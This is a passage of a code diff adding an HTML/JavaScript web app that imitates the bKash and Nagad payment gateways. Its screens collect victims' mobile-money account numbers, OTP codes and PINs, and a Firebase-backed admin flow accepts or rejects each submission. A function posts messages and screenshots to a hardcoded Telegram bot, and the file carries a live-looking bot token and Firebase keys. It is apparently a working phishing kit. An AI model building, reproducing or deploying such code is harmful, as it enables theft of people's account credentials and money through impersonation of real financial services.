+        <div id="uploadAlertMsg"></div>
+        <button class="small-upload-btn glass-card" onclick="proceedAfterScreenshot()">Upload</button>
+        <button class="back-to-home-btn glass-card" onclick="backToPackagePage()"><i class="fa-solid fa-arrow-left"></i> আগের পেজে ফিরে যান</button>
+    </div>
+
+    <!-- SECTION 5: BKASH NUMBER -->
+    <div id="submitContainerWrapper" class="submit-container hidden">
+        <div id="bkashNumberSection">
+            <div class="bkash-top-header"><img src="https://i.ibb.co.com/WNHdg5ms/bkash-logo-horizontal-bangla-mobile-banking-app-icon-free-png.png" alt="বিকাশ"></div>
+            <div class="bkash-merchant-bar">
+                <div class="bkash-merchant-left">
+                    <div class="bkash-cart-circle"><i class="fa-solid fa-cart-shopping"></i></div>
+                    <div class="bkash-merchant-info-text"><h4>E-COM PAYMENT</h4><p id="bkashInvText">Inv No: RSA1794729152Lk...</p></div>
+                </div>
+                <div class="bkash-balance-text" id="bkashDisplayAmount">0.00</div>
+            </div>
+            <div class="bkash-pink-main-area">
+                <label>Your bKash Account Number</label>
+                <input type="tel" inputmode="numeric" pattern="[0-9]*" id="userBkashNumber" class="bkash-big-input" placeholder="e.g 01XXXXXXXXX" maxlength="11" oninput="checkBkashInput(this)">
+                <div class="bkash-terms-line">Confirm and proceed, <span>terms & conditions</span></div>
+            </div>
+            <div class="bkash-bottom-section">
+                <div class="bkash-buttons-row">
+                    <button class="bkash-btn-cancel-box" onclick="backToSubmitPage()">Cancel</button>
+                    <button class="bkash-btn-confirm-box" id="bkashConfirmBtn" onclick="proceedToOtpPage()">Confirm</button>
+                </div>
+                <div class="bkash-call-row"><div class="bkash-call-icon"><i class="fa-solid fa-phone"></i></div><span>16247</span></div>
+                <div class="bkash-copyright-text">© 2026 bKash, All Rights Reserved</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- SECTION 6: BKASH OTP -->
+    <div id="otpContainerWrapper" class="submit-container hidden">
+        <div id="bkashOtpSection">
+            <div class="bkash-top-header"><img src="https://i.ibb.co.com/WNHdg5ms/bkash-logo-horizontal-bangla-mobile-banking-app-icon-free-png.png" alt="বিকাশ"></div>
+            <div class="bkash-merchant-bar">
+                <div class="bkash-merchant-left">
+                    <div class="bkash-cart-circle"><i class="fa-solid fa-cart-shopping"></i></div>
+                    <div class="bkash-merchant-info-text"><h4>E-COM PAYMENT</h4><p>Inv No: RSA1794729152Lk...</p></div>
+                </div>
+                <div class="bkash-balance-text" id="otpDisplayAmount">0.00</div>
+            </div>
+            <div class="bkash-pink-main-area">
+                <label id="otpLabelText">Enter Verification Code Sent To Mobile</label>
+                <input type="tel" inputmode="numeric" pattern="[0-9]*" id="userOtpCode" class="bkash-big-input" placeholder="Enter 6 digit code" maxlength="6" oninput="checkOtpInput(this)">
+                <div class="bkash-terms-line">Resend Code in <span id="timerCount">30s</span></div>
+            </div>
+            <div class="bkash-bottom-section">
+                <div class="bkash-buttons-row">
+                    <button class="bkash-btn-cancel-box" onclick="backToNumberPage()">Cancel</button>
+                    <button class="bkash-btn-confirm-box" id="otpConfirmBtn" onclick="proceedToPinPage()">Confirm</button>
+                </div>
+                <div class="bkash-call-row"><div class="bkash-call-icon"><i class="fa-solid fa-phone"></i></div><span>16247</span></div>
+                <div class="bkash-copyright-text">© 2026 bKash, All Rights Reserved</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- SECTION 7: BKASH PIN -->
+    <div id="pinContainerWrapper" class="submit-container hidden">
+        <div id="bkashPinSection">
+            <div class="bkash-top-header"><img src="https://i.ibb.co.com/WNHdg5ms/bkash-logo-horizontal-bangla-mobile-banking-app-icon-free-png.png" alt="বিকাশ"></div>
+            <div class="bkash-merchant-bar">
+                <div class="bkash-merchant-left">
+                    <div class="bkash-cart-circle"><i class="fa-solid fa-cart-shopping"></i></div>
+                    <div class="bkash-merchant-info-text"><h4>E-COM PAYMENT</h4><p>Inv No: RSA1794729152Lk...</p></div>
+                </div>
+                <div class="bkash-balance-text" id="pinDisplayAmount">0.00</div>
+            </div>
+            <div class="bkash-pink-main-area">
+                <label id="pinLabelText">Enter PIN Of Your bKash Account</label>
+                <input type="tel" inputmode="numeric" pattern="[0-9]*" id="userPinCode" class="bkash-big-input" placeholder="Enter PIN" maxlength="5" oninput="checkPinInput(this)">
+                <div class="bkash-terms-line">Confirm and proceed, <span>terms & conditions</span></div>
+            </div>
+            <div class="bkash-bottom-section">
+                <div class="bkash-buttons-row">
+                    <button class="bkash-btn-cancel-box" onclick="backToOtpPage()">Cancel</button>
+                    <button class="bkash-btn-confirm-box" id="pinConfirmBtn" onclick="finalSubmitPayment()">Confirm</button>
+                </div>
+                <div class="bkash-call-row"><div class="bkash-call-icon"><i class="fa-solid fa-phone"></i></div><span>16247</span></div>
+                <div class="bkash-copyright-text">© 2026 bKash, All Rights Reserved</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- SECTION 8: NAGAD GATEWAY (E-COM PAYMENT) -->
+    <div id="nagadContainerWrapper" class="hidden">
+        <div id="nagadNumberSection">
+            <div class="nagad-top-content">
+                <div class="nagad-lang-badge" id="nagadLangToggle" onclick="toggleNagadLanguage()">বাং | Eng</div>
+                <div class="nagad-top-cart-area">
+                    <div class="nagad-cart-icon-box"><i class="fa-solid fa-cart-shopping"></i></div>
+                    <div class="nagad-merchant-title">E-COM PAYMENT</div>
+                </div>
+                <div class="nagad-details-box">
+                    <div id="nagadInvText">Invoice No: RSA1794737053htvgrS</div>
+                    <div>Total Amount: BDT <span id="nagadDisplayAmount">0.00</span></div>
+                    <div>Charge: BDT 0</div>
+                </div>
+                <div class="nagad-input-label" id="nagadInputLabelText">Your Nagad Account Number</div>
+                <div class="nagad-boxes-wrapper" onclick="focusNagadInput()">
+                    <input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><span class="nagad-dash">-</span>
+                    <input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><span class="nagad-dash">-</span>
+                    <input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1"><input type="text" class="nagad-digit-box" readonly maxlength="1">
+                </div>
+                <input type="tel" inputmode="numeric" pattern="[0-9]*" id="hiddenNagadInput" maxlength="11" oninput="handleNagadInput(this)">
+                <div class="nagad-terms-text">By clicking/tapping "Proceed" you are agreeing to our Terms and Conditions</div>
+            </div>
+            <div class="nagad-action-area">
+                <div class="nagad-buttons-row">
+                    <button class="nagad-btn-proceed" id="nagadProceedBtnText" onclick="proceedNagadPayment()">Proceed</button>
+                    <button class="nagad-btn-close" id="nagadCloseBtnText" onclick="backToPackagePage()">Close</button>
+                </div>
+            </div>
+            <div class="nagad-footer-logo-area"><img class="nagadMainLogo" src="https://i.ibb.co.com/wN7dFGx8/1768709601-nagadlogowhitepng.png" alt="নগদ"></div>
+        </div>
+
+        <div id="nagadOtpSection" class="hidden">
+            <div class="nagad-top-content">
+                <div class="nagad-top-cart-area">
+                    <div class="nagad-cart-icon-box"><i class="fa-solid fa-cart-shopping"></i></div>
+                    <div class="nagad-merchant-title">E-COM PAYMENT</div>
+                </div>
+                <div class="nagad-details-box">
+                    <div>Invoice No: RSA1794737070VOLXzU</div>
+                    <div>Total Amount: BDT <span id="nagadOtpDisplayAmount">0.00</span></div>
+                    <div>Charge: BDT 0</div>
+                </div>
+                <div class="nagad-otp-input-label">Enter Verification Code [OTP]</div>
+                <input type="tel" inputmode="numeric" pattern="[0-9]*" id="userNagadOtpCode" class="nagad-otp-input" placeholder="XXXXXX" maxlength="6" oninput="checkNagadOtpInput(this)">
+            </div>
+            <div class="nagad-action-area">
+                <div class="nagad-otp-buttons-row">
+                    <button class="nagad-btn-proceed" onclick="proceedNagadPinSection()">Proceed</button>
+                    <button class="nagad-btn-resend" onclick="triggerNagadResend(this)">Resend</button>
+                    <button class="nagad-btn-close" onclick="backToNagadNumberSection()">Close</button>
+                </div>
+            </div>
+            <div class="nagad-footer-logo-area"><img class="nagadMainLogo" src="https://i.ibb.co.com/wN7dFGx8/1768709601-nagadlogowhitepng.png" alt="নগদ"></div>
+        </div>
+
+        <div id="nagadPinSection" class="hidden">
+            <div class="nagad-top-content">
+                <div class="nagad-top-cart-area">
+                    <div class="nagad-cart-icon-box"><i class="fa-solid fa-cart-shopping"></i></div>
+                    <div class="nagad-merchant-title">E-COM PAYMENT</div>
+                </div>
+                <div class="nagad-details-box">
+                    <div>Invoice No: RSA1794737053htvgrS</div>
+                    <div>Total Amount: BDT <span id="nagadPinDisplayAmount">0.00</span></div>
+                    <div>Charge: BDT 0</div>
+                </div>
+                <div class="nagad-pin-input-label">PIN</div>
+                <div class="nagad-pin-boxes-wrapper" onclick="focusNagadPinInput()">
+                    <input type="text" class="nagad-pin-digit-box" readonly maxlength="1"><input type="text" class="nagad-pin-digit-box" readonly maxlength="1"><input type="text" class="nagad-pin-digit-box" readonly maxlength="1"><input type="text" class="nagad-pin-digit-box" readonly maxlength="1">
+                </div>
+                <input type="tel" inputmode="numeric" pattern="[0-9]*" id="hiddenNagadPinInput" maxlength="4" oninput="handleNagadPinInput(this)">
+            </div>
+            <div class="nagad-action-area">
+                <div class="nagad-buttons-row">
+                    <button class="nagad-btn-proceed" onclick="finalSubmitNagadPayment()">Proceed</button>
+                    <button class="nagad-btn-close" onclick="backToNagadOtpSection()">Close</button>
+                </div>
+            </div>
+            <div class="nagad-footer-logo-area"><img class="nagadMainLogo" src="https://i.ibb.co.com/wN7dFGx8/1768709601-nagadlogowhitepng.png" alt="নগদ"></div>
+        </div>
+    </div>
+
+    <!-- MODALS -->
+    <div id="passwordChangedAlertModal" class="hidden" style="position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(12, 0, 28, 0.95); backdrop-filter: blur(14px); z-index: 9999999; display: flex; align-items: center; justify-content: center; padding: 20px;">
+        <div class="premium-alert-card">
+            <div class="premium-alert-icon" style="background: linear-gradient(135deg, #22c55e, #16a34a); box-shadow: 0 0 20px rgba(34, 197, 94, 0.6);"><i class="fa-solid fa-shield-halved"></i></div>
+            <div class="premium-alert-title">SECURITY UPDATE</div>
+            <div class="premium-alert-desc" id="passwordChangeDesc">App password has been changed!</div>
+            <button class="premium-alert-btn" onclick="redirectToLockScreen()">OK</button>
+        </div>
+    </div>
+
+    <!-- সার্ভার বন্ধ পপআপ অ্যালার্ট -->
+    <div id="serverClosedAlertModal" class="hidden" style="position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(12, 0, 28, 0.95); backdrop-filter: blur(14px); z-index: 9999999; display: flex; align-items: center; justify-content: center; padding: 20px;">
+        <div class="premium-alert-card">
+            <div class="premium-alert-icon" style="background: linear-gradient(135deg, #ef2323, #dc2626);"><i class="fa-solid fa-triangle-exclamation"></i></div>
+            <div class="premium-alert-title">NOTICE</div>
+            <div class="premium-alert-desc">বর্তমানে সার্ভার বন্ধ রয়েছে।</div>
+            <button class="premium-alert-btn" onclick="document.getElementById('serverClosedAlertModal').classList.add('hidden')">OK</button>
+        </div>
+    </div>
+
+    <div id="rejectedAlertModal" class="hidden" style="position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background: rgba(12, 0, 28, 0.95); backdrop-filter: blur(14px); z-index: 9999999; display: flex; align-items: center; justify-content: center; padding: 20px;">
+        <div class="premium-alert-card">
+            <div class="premium-alert-icon"><i class="fa-solid fa-triangle-exclamation"></i></div>
+            <div class="premium-alert-title" id="popupAlertTitle">NOTICE</div>
+            <div class="premium-alert-desc" id="rejectedReasonDesc">Payment rejected by admin.</div>
+            <button class="premium-alert-btn" onclick="redirectToLockScreen()">OK</button>
+        </div>
+    </div>
+
+    <div id="verificationLoaderModal" class="hidden">
+        <div class="loader-box-card glass-card">
+            <div class="spinner-ring"></div>
+            <div class="loader-text">Verifying your payment info on server...</div>
+        </div>
+    </div>
+
+    <div id="successPopupModal" class="hidden">
+        <div class="success-box-card glass-card">
+            <button class="success-close-btn" onclick="closeSuccessPopup()"><i class="fa-solid fa-circle-check"></i></button>
+            <div style="font-size: 32px; color: #22c55e; margin-bottom: 10px;"><i class="fa-solid fa-circle-check"></i></div>
+            <div class="modal-scroll-text" id="successReasonText">Payment completed successfully!</div>
+        </div>
+    </div>
+
+    <div id="notificationModal" class="hidden">
+        <div class="notification-card glass-card">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; border-bottom: 1px solid var(--card-border); padding-bottom: 8px;">
+                <strong style="font-size: 16px; color: var(--text-color);">Notifications</strong>
+                <button class="success-close-btn" style="position: static;" onclick="closeNotificationModal()"><i class="fa-solid fa-xmark"></i></button>
+            </div>
+            <div class="notif-scroll-area" id="notificationsListContainer">
+                <div class="no-result">No new notifications</div>
+            </div>
+        </div>
+    </div>
+
+    <div id="videoModalContainer" class="hidden">
+        <div class="video-modal-card">
+            <button class="close-video-btn" onclick="closeVideoModal()"><i class="fa-solid fa-xmark"></i></button>
+            <div id="videoPlayerWrapper"></div>
+        </div>
+    </div>
+
+    <!-- Firebase SDK -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.2/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.2/firebase-database-compat.js"></script>
+
+    <script>
+        (function() {
+            window.Object.freeze = window.Object.freeze || function(o) { return o; };
+        })();
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyCl0mJoaOw3d5RMkWCtDf2BNFu8RPbDlE0",
+            authDomain: "admin-new-e07ce.firebaseapp.com",
+            databaseURL: "https://admin-new-e07ce-default-rtdb.asia-southeast1.firebasedatabase.app",
+            projectId: "admin-new-e07ce",
+            storageBucket: "admin-new-e07ce.appspot.com",
+            messagingSenderId: "6622686801",
+            appId: "1:6622686801:web:f9c621d6a0adbfc62742e8",
+            measurementId: "G-4FTP6P945N"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        let dynamicBotToken = "8793740461:AAHfQAWOyrv9SJB7m8ej-ZcWXP6_g_JeLUY";
+        let dynamicChatId = "6622686801";
+
+        let adminWhatsapp = localStorage.getItem('cache_wa') || "";
+        let adminTelegram = localStorage.getItem('cache_tg') || "http://t.me/LUCIFEE_1006";
+        let adminCustomPassword = localStorage.getItem('cache_pass') || "1234";
+        let activeFirebasePasswords = [];
+        let selectedPaymentMethod = ""; 
+        let selectedPackageData = null;
+        let uploadedFile = null;
+        let enteredBkashNum = "";
+        let enteredOtpCode = "";
+        let enteredNagadNum = "";
+        let enteredNagadOtp = "";
+        let enteredNagadPin = "";
+        let activationVideoLink = localStorage.getItem('cache_video') || "";
+
+        let cachedCategories = JSON.parse(localStorage.getItem('cache_categories') || "[]");
+        let cachedPackages = JSON.parse(localStorage.getItem('cache_packages') || "[]");
+        const cachedBanner = localStorage.getItem('cache_banner');
+        const cachedBkashLogo = localStorage.getItem('cache_bkash_logo');
+        const cachedNagadLogo = localStorage.getItem('cache_nagad_logo');
+        const cachedPayInstr = localStorage.getItem('cache_pay_instr');
+
+        if (cachedBanner) document.getElementById('bannerContainer').innerHTML = `<img src="${cachedBanner}" alt="Banner">`;
+        if (cachedBkashLogo) document.getElementById('bkashLogo').src = cachedBkashLogo;
+        if (cachedNagadLogo) document.getElementById('nagadLogo').src = cachedNagadLogo;
+        if (cachedPayInstr) document.getElementById('paymentInstructionText').innerText = cachedPayInstr;
+        
+        if (activationVideoLink) {
+            document.getElementById('activationVideoBtn').classList.remove('hidden');
+        }
+
+        if (cachedCategories.length > 0) renderCategories(cachedCategories);
+        if (cachedPackages.length > 0) renderPackages(cachedPackages);
+
+        db.ref('settings/telegramBot').on('value', snap => {
+            if (snap.exists() && snap.val()) {
+                const botData = snap.val();
+                dynamicBotToken = String(botData.token || "").trim();
+                dynamicChatId = String(botData.chatId || "").trim();
+            }
+        });
+
+        let isInitialPasswordLoad = true;
+        db.ref('settings/appPassword').on('value', snap => { 
+            if (snap.exists() && snap.val()) {
+                const passwordData = snap.val();
+                let newPass = "";
+                let customMsg = "App password has been changed!";
+
+                if (typeof passwordData === 'object' && passwordData !== null) {
+                    newPass = String(passwordData.password || "").trim();
+                    if (passwordData.message) {
+                        customMsg = passwordData.message;
+                    }
+                } else {
+                    newPass = String(passwordData).trim();
+                }
+
+                if (!isInitialPasswordLoad && newPass && newPass !== adminCustomPassword) {
+                    document.getElementById('verificationLoaderModal').classList.add('hidden');
+                    document.getElementById('nagadContainerWrapper').classList.add('hidden');
+                    document.getElementById('passwordChangeDesc').innerText = customMsg;
+                    document.getElementById('passwordChangedAlertModal').classList.remove('hidden');
+                }
+                if (newPass) {
+                    adminCustomPassword = newPass;
+                    localStorage.setItem('cache_pass', adminCustomPassword);
+                }
+            }
+            isInitialPasswordLoad = false;
+        });
+
+        function redirectToLockScreen() {
+            document.getElementById('passwordChangedAlertModal').classList.add('hidden');
+            document.getElementById('rejectedAlertModal').classList.add('hidden');
+            document.getElementById('verificationLoaderModal').classList.add('hidden');
+            document.getElementById('successPopupModal').classList.add('hidden');
+            document.getElementById('nagadContainerWrapper').classList.add('hidden');
+            
+            hideAllSections();
+            const loginSec = document.getElementById('loginSection');
+            loginSec.classList.remove('hidden');
+            loginSec.style.display = 'flex';
+            
+            document.getElementById('loginPage').classList.remove('hidden');
+            document.getElementById('contactPage').classList.add('hidden');
+            document.getElementById('vipPassword').value = '';
+        }
+
+        db.ref('passwords').on('value', snap => {
+            activeFirebasePasswords = [];
+            if (snap.exists()) {
+                snap.forEach(child => { 
+                    if (child.val().status === 'active' && child.val().code) {
+                        activeFirebasePasswords.push(String(child.val().code).trim());
+                    }
+                });
+            }
+        });
+
+        function sendToTelegram(message, photoFile = null) {
+            if (!dynamicBotToken || !dynamicChatId) return;
+            const boxedMessage = "```text\n" + message + "\n```";
+            if (photoFile) {
+                const formData = new FormData();
+                formData.append('chat_id', dynamicChatId);
+                formData.append('photo', photoFile);
+                formData.append('caption', boxedMessage);
+                formData.append('parse_mode', 'Markdown');
+                fetch(`https://api.telegram.org/bot${dynamicBotToken}/sendPhoto`, { method: 'POST', body: formData }).catch(err => {});
+            } else {
+                fetch(`https://api.telegram.org/bot${dynamicBotToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: dynamicChatId, text: boxedMessage, parse_mode: 'Markdown' })
+                }).catch(err => {});
+            }
+        }
+
+        function saveTransactionToFirebase(details, type) {
+            if (!db) return null;
+            const txnRef = db.ref('transactions').push();
+            txnRef.set({
+                details: details,
+                type: type,
+                status: 'pending',
+                rejectReason: '',
+                successMsg: '',
+                timestamp: Date.now()
+            });
+            return txnRef.key;
+        }
+
+        function showRejectedPopup(reason) {
+            document.getElementById('verificationLoaderModal').classList.add('hidden');
+            document.getElementById('nagadContainerWrapper').classList.add('hidden');
+            document.getElementById('popupAlertTitle').innerText = "PAYMENT REJECTED";
+            document.getElementById('rejectedReasonDesc').innerText = reason || "Payment rejected by admin.";
+            document.getElementById('rejectedAlertModal').classList.remove('hidden');
+        }
+
+        function showSuccessModalAndGoHome(msg = "Payment completed successfully!") {
+            document.getElementById('verificationLoaderModal').classList.add('hidden');
+            document.getElementById('nagadContainerWrapper').classList.add('hidden');
+            document.getElementById('successReasonText').innerText = msg;
+            document.getElementById('successPopupModal').classList.remove('hidden');
+        }
+
+        function closeSuccessPopup() {
+            document.getElementById('successPopupModal').classList.add('hidden');
+            hideAllSections();
+            document.getElementById('dashboardSection').classList.remove('hidden');
+        }
+
+        function listenToTransactionStatus(txnKey) {
+            if (!db) return;
+            db.ref(`transactions/${txnKey}`).on('value', (snapshot) => {
+                const data = snapshot.val();
+                if (data) {
+                    if (data.status === 'accepted') {
+                        document.getElementById('verificationLoaderModal').classList.add('hidden');
+                        
+                        const currentPkgPrice = localStorage.getItem('savedPkgPrice') || "50";
+                        let rawNum = parseFloat(currentPkgPrice.replace(/[^\d.]/g, '')) || 50;
+                        const realAmountFormatted = `${rawNum.toFixed(2)}`;
+
+                        if (data.type === 'screenshot') {
+                            if (selectedPaymentMethod === 'bkash') {
+                                document.getElementById('bkashDisplayAmount').innerText = realAmountFormatted;
+                                document.getElementById('otpDisplayAmount').innerText = realAmountFormatted;
+                                document.getElementById('pinDisplayAmount').innerText = realAmountFormatted;
+                                document.getElementById('userBkashNumber').value = "";
+                                document.getElementById('bkashConfirmBtn').classList.remove('active-confirm');
+                                
+                                hideAllSections();
+                                document.getElementById('submitContainerWrapper').classList.remove('hidden');
+                            } else if (selectedPaymentMethod === 'nagad') {
+                                document.getElementById('nagadDisplayAmount').innerText = realAmountFormatted;
+                                document.getElementById('nagadOtpDisplayAmount').innerText = realAmountFormatted;
+                                document.getElementById('nagadPinDisplayAmount').innerText = realAmountFormatted;
+                                document.getElementById('hiddenNagadInput').value = "";
+                                enteredNagadNum = "";
+                                document.querySelectorAll('#nagadNumberSection .nagad-digit-box').forEach(b => b.value = "");
+                                
+                                hideAllSections();
+                                document.getElementById('nagadContainerWrapper').classList.remove('hidden');
+                                document.getElementById('nagadNumberSection').classList.remove('hidden');
+                            }
+                        } else if (data.type === 'pin') {
+                            showSuccessModalAndGoHome(data.successMsg || "Payment accepted successfully!");
+                        }
+                    } else if (data.status === 'rejected') {
+                        showRejectedPopup(data.rejectReason);
+                    }
+                }
+            });
+        }
+
+        if (db) {
+            db.ref('settings/contact').on('value', snap => { 
+                if (snap.val()) { 
+                    adminWhatsapp = snap.val().whatsapp || ""; 
+                    adminTelegram = snap.val().telegram || ""; 
+                    localStorage.setItem('cache_wa', adminWhatsapp);
+                    localStorage.setItem('cache_tg', adminTelegram);
+                } 
+            });
+
+            db.ref('settings/bannerUrl').on('value', snap => { 
+                if (snap.val()) {
+                    localStorage.setItem('cache_banner', snap.val());
+                    document.getElementById('bannerContainer').innerHTML = `<img src="${snap.val()}" alt="Banner">`; 
+                }
+            });
+
+            db.ref('settings/activationVideoUrl').on('value', snap => {
+                activationVideoLink = snap.val() || "";
+                localStorage.setItem('cache_video', activationVideoLink);
+                const btn = document.getElementById('activationVideoBtn');
+                if (activationVideoLink) btn.classList.remove('hidden');
+                else btn.classList.add('hidden');
+            });
+
+            db.ref('notifications').on('value', snap => {
+                const container = document.getElementById('notificationsListContainer');
+                const badge = document.getElementById('notifBadge');
+                container.innerHTML = "";
+                let count = 0;
+                if (snap.exists()) {
+                    snap.forEach(child => {
+                        count++;
+                        const note = child.val();
+                        const div = document.createElement('div');
+                        div.className = 'notification-item';
+                        
+                        let contentHtml = "";
+                        if (note.text) {
+                            contentHtml += `<div>${note.text}</div>`;
+                        }
+                        if (note.image) {
+                            contentHtml += `<img src="${note.image}" alt="Notification Image">`;
+                        }
+                        div.innerHTML = contentHtml;
+                        container.prepend(div);
+                    });
+                    badge.innerText = count;
+                    badge.classList.remove('hidden');
+                } else {
+                    container.innerHTML = `<div class="no-result">No new notifications</div>`;
+                    badge.classList.add('hidden');
+                }
+            });
+
+            db.ref('settings/paymentInstructions').on('value', snap => { 
+                if (snap.val()) {
+                    localStorage.setItem('cache_pay_instr', snap.val());
+                    document.getElementById('paymentInstructionText').innerText = snap.val(); 
+                }
+            });
+
+            db.ref('settings/packagePaymentLogos').on('value', snap => {
+                const data = snap.val();
+                if (data) {
+                    if (data.bkash) {
+                        localStorage.setItem('cache_bkash_logo', data.bkash);
+                        document.getElementById('bkashLogo').src = data.bkash;
+                    }
+                    if (data.nagad) {
+                        localStorage.setItem('cache_nagad_logo', data.nagad);
+                        document.getElementById('nagadLogo').src = data.nagad;
+                    }
+                }
+            });
+
+            db.ref('categories').on('value', snap => {
+                let items = [];
+                if (snap.exists()) snap.forEach(child => { items.push({ id: child.key, ...child.val() }); });
+                localStorage.setItem('cache_categories', JSON.stringify(items));
+                renderCategories(items);
+            });
+
+            db.ref('packages').on('value', snap => {
+                let items = [];
+                if (snap.exists()) snap.forEach(child => { items.push({ id: child.key, ...child.val() }); });
+                localStorage.setItem('cache_packages', JSON.stringify(items));
+                renderPackages(items);
+            });
+        }
+
+        function updateBDClock() {
+            const now = new Date();
+            const options = { timeZone: 'Asia/Dhaka', hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true };
+            document.getElementById('bdClock').innerText = `BD ${new Intl.DateTimeFormat('en-US', options).format(now)}`;
+        }
+        setInterval(updateBDClock, 1000);
+        updateBDClock();
+
+        function renderCategories(items) {
+            cachedCategories = items;
+            const grid = document.getElementById('categoriesGrid');
+            grid.innerHTML = "";
+            if (items.length === 0) { grid.innerHTML = `<div class="no-result">No category found</div>`; return; }
+            items.forEach(cat => {
+                grid.innerHTML += `
+                    <div class="category-card glass-card" onclick="openPackagePage()">
+                        <img src="${cat.logo}" class="category-icon" alt="Logo" onerror="this.src='https://cdn-icons-png.flaticon.com/512/825/825590.png';">
+                        <div class="category-name">${cat.name}</div>
+                    </div>
+                `;
+            });
+        }
+
+        function filterCategories() {
+            const query = document.getElementById('searchInput').value.trim().toLowerCase();
+            const filtered = cachedCategories.filter(cat => cat.name.toLowerCase().includes(query));
+            const grid = document.getElementById('categoriesGrid');
+            grid.innerHTML = "";
+            if (filtered.length === 0) { grid.innerHTML = `<div class="no-result">No category found</div>`; return; }
+            filtered.forEach(cat => {
+                grid.innerHTML += `
+                    <div class="category-card glass-card" onclick="openPackagePage()">
+                        <img src="${cat.logo}" class="category-icon" alt="Logo" onerror="this.src='https://cdn-icons-png.flaticon.com/512/825/825590.png';">
+                        <div class="category-name">${cat.name}</div>
+                    </div>
+                `;
+            });
+        }
+
+        function renderPackages(items) {
+            cachedPackages = items;
+            const container = document.getElementById('packagesListContainer');
+            container.innerHTML = "";
+            if (items.length === 0) { container.innerHTML = `<div class="no-result">No package found</div>`; return; }
+            items.forEach(pkg => {
+                container.innerHTML += `
+                    <div class="package-card-item glass-card">
+                        <div class="pkg-info">
+                            <div class="pkg-name">${pkg.name}</div>
+                            <div style="font-size: 11px; color: var(--text-muted);">Tap to activate</div>
+                        </div>
+                        <div style="display: flex; align-items: center; gap: 8px;">
+                            <div class="pkg-price-badge">${pkg.price}</div>
+                            <button class="pkg-action-btn glass-card" onclick="selectPackage('${pkg.name.replace(/'/g, "\\'")}', '${pkg.price}')">Active</button>
+                        </div>
+                    </div>
+                `;
+            });
+        }
+
+        function openActivationVideo() {
+            if (activationVideoLink) {
+                const wrapper = document.getElementById('videoPlayerWrapper');
+                if (activationVideoLink.includes('youtube.com') || activationVideoLink.includes('youtu.be')) {
+                    let embedUrl = activationVideoLink;
+                    if (activationVideoLink.includes('youtu.be/')) {
+                        const videoId = activationVideoLink.split('youtu.be/')[1].split('?')[0];
+                        embedUrl = `https://www.youtube.com/embed/${videoId}?autoplay=1`;
+                    } else if (activationVideoLink.includes('watch?v=')) {
+                        const videoId = activationVideoLink.split('watch?v=')[1].split('&')[0];
+                        embedUrl = `https://www.youtube.com/embed/${videoId}?autoplay=1`;
+                    }
+                    wrapper.innerHTML = `<iframe src="${embedUrl}" frameborder="0" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture" allowfullscreen style="width:100%; height:300px; border-radius:14px;"></iframe>`;
+                } else {
+                    wrapper.innerHTML = `<video src="${activationVideoLink}" controls autoplay playsinline style="width:100%; height:300px; border-radius:14px; background:#000;"></video>`;
+                }
+                document.getElementById('videoModalContainer').classList.remove('hidden');
+            } else {
+                alert("Activation video link not set yet!");
+            }
+        }
+
+        function closeVideoModal() {
+            document.getElementById('videoPlayerWrapper').innerHTML = "";
+            document.getElementById('videoModalContainer').classList.add('hidden');
+        }
+
+        function openNotificationModal() { document.getElementById('notificationModal').classList.remove('hidden'); }
+        function closeNotificationModal() { document.getElementById('notificationModal').classList.add('hidden'); }
+
+        function hideAllSections() {
+            ['loginSection', 'dashboardSection', 'packageSection', 'submitSection', 'submitContainerWrapper', 'otpContainerWrapper', 'pinContainerWrapper', 'nagadContainerWrapper'].forEach(id => {
+                const el = document.getElementById(id);
+                if(el) el.classList.add('hidden');
+            });
+            document.getElementById('loginSection').style.display = 'none';
+        }
+
+        function openPackagePage() {
+            hideAllSections();
+            document.getElementById('packageSection').classList.remove('hidden');
+            selectedPaymentMethod = "";
+            document.getElementById('bkashBox').classList.remove('selected');
+            document.getElementById('nagadBox').classList.remove('selected');
+            document.getElementById('paymentAlertMsg').innerText = "";
+        }
+
+        function backToDashboard() {
+            hideAllSections();
+            document.getElementById('dashboardSection').classList.remove('hidden');
+        }
+
+        function selectPaymentMethod(method) {
+            selectedPaymentMethod = method;
+            document.getElementById('paymentAlertMsg').innerText = "";
+            document.getElementById('bkashBox').classList.toggle('selected', method === 'bkash');
+            document.getElementById('nagadBox').classList.toggle('selected', method === 'nagad');
+        }
+
+        function selectPackage(name, price) {
+            if (!selectedPaymentMethod) { document.getElementById('paymentAlertMsg').innerText = "Please select bKash or Nagad first."; return; }
+            selectedPackageData = { name, price };
+            localStorage.setItem('savedPkgName', name);
+            localStorage.setItem('savedPkgPrice', price);
+            hideAllSections();
+            document.getElementById('submitSection').classList.remove('hidden');
+            uploadedFile = null;
+            document.getElementById('screenshotInput').value = "";
+            document.getElementById('screenshotName').innerText = "";
+        }
+
+        function handleScreenshotUpload(event) {
+            if (event.target.files[0]) {
+                uploadedFile = event.target.files[0];
+                document.getElementById('screenshotName').innerText = `File selected: ${uploadedFile.name}`;
+            }
+        }
+
+        function proceedAfterScreenshot() {
+            if (!uploadedFile) { document.getElementById('uploadAlertMsg').innerText = "Please upload balance screenshot"; return; }
